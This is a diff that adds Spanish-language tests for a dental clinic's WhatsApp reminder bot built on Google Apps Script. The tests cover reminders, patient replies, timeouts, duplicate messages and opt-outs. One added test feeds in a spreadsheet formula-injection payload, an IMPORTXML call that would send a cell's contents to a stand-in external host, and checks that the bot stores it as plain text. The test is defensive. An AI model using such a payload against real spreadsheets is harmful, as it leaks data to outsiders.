@@ -77,6 +77,8 @@ const e0 = enviados.find(e => e.b.template.name === 'recordatorio_cita');
 OK('4 la plantilla, el idioma, el token y los botones «PRUEBA:' + CID + ':CONF|…»', e0 && e0.url === 'https://graph.facebook.com/v21.0/111/messages' && e0.auth === 'Bearer token-ficticio' && e0.b.template.language.code === 'es' &&
   e0.b.template.components[1].parameters[0].payload === 'PRUEBA:' + CID + ':CONF|c1', e0 && e0.b.template.components);
 OK('4 en prueba la cita NO queda «avisada»', !lista().find(x => x.id === 'c1').avisadaWa);
+const hojaAt = () => { const h = s.ctx.getSheet(); return JSON.stringify(h.getRange(1, 1, h.getLastRow(), s.ctx.COLS.length).getValues()); };
+const antesReal = hojaAt();
 /* 5 · real */
 enviados.length = 0; setCfg({ modo: 'real' }); r = s.ctx.botCorrer({});
 OK('5 real: 5 enviados, cada uno a su paciente', r.enviados === 5 && enviados.map(e => e.b.to).sort().join() === ['59170011111', '59170044444', '59170055555', '59170088888', '59171011111'].sort().join(), enviados.map(e => e.b.to));
@@ -84,6 +86,7 @@ const c1 = lista().find(x => x.id === 'c1');
 OK('5 la cita de Ana queda avisada en el panel (contactado), sin tocar su plata', c1.contactado === true && !!c1.avisadaWa && c1.acuenta === 0 && c1.estado === 'Agendada', c1);
 const cum = enviados.find(e => e.b.template.name === 'feliz_cumple'), ctl = enviados.find(e => e.b.template.name === 'control_pendiente');
 OK('5 el cumpleaños sin botones; el control con «Quiero agendar / Ahora no»', cum && cum.b.template.components.length === 1 && ctl && ctl.b.template.components.length === 3 && /^spadental|^cosmetic/.test(ctl.b.template.components[1].parameters[0].payload));
+OK('5 mandar NO escribe en la hoja de atenciones', hojaAt() === antesReal);
 enviados.length = 0; r = s.ctx.botCorrer({});
 OK('5 otra corrida el mismo día: no repite a nadie', r.enviados === 0 && enviados.length === 0, r);
 /* 6 · horario y tope */
@@ -99,6 +102,7 @@ OK('6 con tope 2: manda 2 y deja el resto', r.enviados === 2 && r.omitidos >= 2,
 falla = true; enviados.length = 0; setCfg({ tope: 60 }); r = s.ctx.botCorrer({}); falla = false;
 OK('7 si Meta rechaza, queda «error» con el motivo y se puede reintentar al otro día', r.errores >= 1 && bandeja().some(f => f.estado === 'error' && /Template name does not exist/.test(f.detalle)), r);
 
+const antesResp = hojaAt();
 /* 8 · las respuestas (vienen del relé) */
 const filaAna = bandeja().find(f => f.clave === 'cita|c1|2026-12-17' && f.estado === 'enviado');
 const entra = (msgs, statuses, secreto) => JSON.parse(s.ctx.doPost({ postData: { contents: JSON.stringify({ action: 'waEntrante', secreto: secreto === undefined ? 'secreto-ficticio' : secreto,
@@ -123,21 +127,61 @@ OK('8 un «Confirmo» de una prueba no confirma la cita real', !lista().find(q =
 x = entra([], [{ id: filaElena.wamid, status: 'delivered' }]);
 OK('8 un estado de Meta no pisa una respuesta', bandeja().find(f => f.fila === filaElena.fila).estado === 'respondido');
 const filaHugo = bandeja().find(f => f.paciente === 'Hugo Blanqueamiento' && f.estado === 'enviado');
+function filaHugo0() { return filaHugo.wamid; }
 entra([], [{ id: filaHugo.wamid, status: 'read' }]);
 OK('8 «leído» queda en la bandeja', bandeja().find(f => f.fila === filaHugo.fila).estado === 'leido');
+OK('8b confirmar / reprogramar / quiero agendar NO escriben en la hoja de atenciones', hojaAt() === antesResp);
+/* 8c · Meta tardó y no se sabe si salió: queda «enviando» y no se repite */
+sv({ id: 'z1', fecha: '2026-12-18', hora: '12:00', paciente: 'Pía Meta Lenta', celular: '73011111', estado: 'Agendada' });
+const fetchReal = UrlFetchApp.fetch; UrlFetchApp.fetch = () => { throw new Error('Timeout'); };
+r = s.ctx.botCorrer({}); UrlFetchApp.fetch = fetchReal;
+const filaPia = bandeja().find(f => f.clave === 'cita|z1|2026-12-18');
+OK('8c si Meta no contesta, la fila queda «enviando» con el motivo', filaPia && filaPia.estado === 'enviando' && /Timeout/.test(filaPia.detalle), filaPia);
+enviados.length = 0; ahora = '2026-12-17T15:00:00Z'; s.ctx.botCorrer({});
+OK('8c y en la hora siguiente NO se le vuelve a mandar', !enviados.some(e => e.b.to === '59173011111'));
+OK('8c para el panel cuenta como avisada (recepción no la manda de nuevo a mano)', !!lista().find(q => q.id === 'z1').avisadaWa);
+/* 8d · tocó «Confirmo» de una cita que recepción ya movió */
+const filaPiaId = filaPia.wamid;
+s.ctx.botResponderFila(filaPia.fila, null, 'enviado'); s.ctx.botHojaWa().getRange(filaPia.fila, 10, 1, 1).setValues([['wamid.pia']]);
+sv(Object.assign({}, lista().find(q => q.id === 'z1'), { fecha: '2026-12-22' }));
+enviados.length = 0;
+entra([{ from: '59173011111', id: 'in20', type: 'button', context: { id: 'wamid.pia' }, button: { payload: CID + ':CONF|z1' } }]);
+const z1 = lista().find(q => q.id === 'z1');
+OK('8d la cita movida al 22/12 NO queda confirmada y se le dice que recepción le escribe', !z1.confirmadaWa && enviados.some(e => /Esa cita ya cambió/.test((e.b.text || {}).body || '')), z1.confirmadaWa);
+OK('8d …y en la bandeja queda que tocó Confirmo con la cita cambiada', /ya había cambiado/.test(bandeja().find(f => f.fila === filaPia.fila).respuesta));
+/* 8e · el mismo aviso de Meta dos veces */
+enviados.length = 0;
+entra([{ from: '59170033333', id: 'dup1', type: 'text', text: { body: 'hola' } }]); entra([{ from: '59170033333', id: 'dup1', type: 'text', text: { body: 'hola' } }]);
+OK('8e el mismo mensaje repetido por Meta se procesa una sola vez', bandeja().filter(f => f.clave === 'msj|dup1').length <= 1);
+/* 8f · fórmulas: lo que escribe un desconocido entra como texto */
+entra([{ from: '59170033333', id: 'f1', context: { id: filaHugo0() }, type: 'text', text: { body: '=IMPORTXML("https://x.example/?q="&A1,"//a")' } }]);
+const hw = s.ctx.botHojaWa(); const ff = hw.getRange(1, 1, hw.getLastRow(), 13).getValues().find(f => /IMPORTXML/.test(String(f[12])));
+OK('8f un mensaje «=IMPORTXML(…)» se guarda como texto, no como fórmula', ff && /^'=/.test(String(ff[12])), ff && ff[12]);
 /* 9 · baja */
 enviados.length = 0;
 entra([{ from: '59170088888', id: 'in6', type: 'text', context: { id: filaHugo.wamid }, text: { body: 'BAJA' } }]);
 OK('9 «BAJA»: queda en la lista y se le confirma', s.ctx.botCfgLeer().bajas.indexOf('59170088888') >= 0 && enviados.some(e => /no le enviaremos más/.test((e.b.text || {}).body || '')));
 sv({ id: 'b2', fecha: '2026-12-18', paciente: 'Hugo Blanqueamiento', celular: '70088888', estado: 'Agendada' });
 OK('9 con la baja, Hugo ya no aparece aunque tenga una cita', !s.ctx.botCandidatos('2026-12-17', s.ctx.botCfgLeer()).some(c => c.tel === '59170088888'));
+entra([{ from: '59172022222', id: 'in30', type: 'text', text: { body: 'quiero darme de baja por favor' } }]);
+OK('9 «quiero darme de baja» también vale, aunque no sea respuesta a un mensaje y la clínica no sea la principal', s.ctx.botCfgLeer().bajas.indexOf('59172022222') >= 0);
+OK('9 «me bajó la presión» NO es una baja', (entra([{ from: '59172033333', id: 'in31', type: 'text', text: { body: 'me bajó la presión' } }]), s.ctx.botCfgLeer().bajas.indexOf('59172033333') < 0));
 /* 10 · texto suelto: sin principal no contesta; con principal, una vez por día */
 enviados.length = 0;
 entra([{ from: '59179999999', id: 'in7', type: 'text', text: { body: 'hola, cuánto cuesta un implante?' } }]);
 OK('10 texto suelto sin «principal»: no lo toma esta clínica', enviados.length === 0);
 P.setProperty('WA_PRINCIPAL', 'si');
 entra([{ from: '59179999999', id: 'in8', type: 'text', text: { body: 'hola?' } }]); entra([{ from: '59179999999', id: 'in9', type: 'text', text: { body: 'hola??' } }]);
-OK('10 con «principal»: queda anotado para recepción y contesta UNA vez adónde escribir', bandeja().filter(f => f.tipo === 'mensaje').length === 2 && enviados.filter(e => /solo para recordatorios/.test((e.b.text || {}).body || '')).length === 1);
+OK('10 con «principal»: queda anotado para recepción y contesta UNA vez adónde escribir', bandeja().filter(f => f.tipo === 'mensaje' && f.tel === '59179999999').length === 2 && enviados.filter(e => /solo para recordatorios/.test((e.b.text || {}).body || '')).length === 1);
+setCfg({ modo: 'apagado' }); enviados.length = 0;
+entra([{ from: '59179999998', id: 'in40', type: 'text', text: { body: 'hola' } }]);
+entra([{ from: '59170011111', id: 'in41', type: 'button', button: { payload: CID + ':CONF|c1' } }]);
+OK('10 apagado: anota lo que llega pero no le contesta a nadie', enviados.length === 0 && bandeja().some(f => f.clave === 'msj|in40'));
+setCfg({ modo: 'real' });
+/* 10b · el bot usa los Ajustes que le copia el panel (nombre de la clínica, meses de limpieza) */
+const cbx = s.ctx.botCfgLeer(); cbx.panel = { clinica: 'Clínica Ficticia', ctrlLimpiezaMeses: 6, ctrlOrtoDias: 30 }; s.ctx.botCfgEscribir(cbx);
+sv({ id: 'w1', fecha: '2026-12-18', paciente: 'Rita Nombre Clinica', celular: '73022222', estado: 'Agendada' });
+OK('10b el mensaje lleva el nombre de la clínica que está en Ajustes del panel', (s.ctx.botCandidatos('2026-12-17', s.ctx.botCfgLeer()).find(c => c.citaId === 'w1') || { vars: [] }).vars[1] === 'Clínica Ficticia');
 /* 11 · instalar */
 s.ctx.instalarBot();
 OK('11 instalarBot crea UN activador, cada hora', triggers.length === 1 && triggers[0].f === 'botDiario' && triggers[0].cada === 1, triggers);
@@ -166,6 +210,10 @@ const pv = pg.ctx.doBotVer(adm), pd = pg.ctx.doBotVer({ rol: 'doctora', prof: 'D
 OK('12 panel: la dueña y recepción ven el bot (modo apagado de fábrica); la doctora no', pv.ok && pv.bot.modo === 'apagado' && pe.ok && pd.error === 'sin_permiso', pv.bot);
 OK('12 panel: recepción no puede cambiar el modo', pg.ctx.doBotCfg({ modo: 'real' }, { rol: 'equipo', prof: '' }).error === 'sin_permiso');
 OK('12 panel: la vista no trae el token ni la lista de bajas', !JSON.stringify(pv).includes('token-ficticio') && !('bajas' in pv.bot));
+const cfgP = pg.ctx.leerCfg() || {}; cfgP.clinica = 'Nombre De Ajustes'; cfgP.ctrlLimpiezaMeses = 4; pg.ctx.escribirCfg(cfgP);
+pg.ctx.doBotVer(adm);
+OK('12 al abrir el chatbot, el panel deja en «_Bot» los Ajustes que el bot necesita', (pg.ctx.botCfgLeer().panel.clinica === 'Nombre De Ajustes' && pg.ctx.botCfgLeer().panel.ctrlLimpiezaMeses === 4), pg.ctx.botCfgLeer().panel);
+OK('12 el panel no escribe en la bandeja «_WhatsApp» (es solo del bot)', pg.ctx.botFilasWa().length === 0);
 const srcPanel = require('fs').readFileSync(PANEL_GS, 'utf8');
 OK('12 el Apps Script del panel NO usa UrlFetchApp ni ScriptApp (no pide permisos nuevos)', !/UrlFetchApp|ScriptApp/.test(srcPanel));
 OK('sin salir a la red: todo fue al WhatsApp simulado', enviados.every(e => /^https:\/\/graph\.facebook\.com\//.test(e.url)));
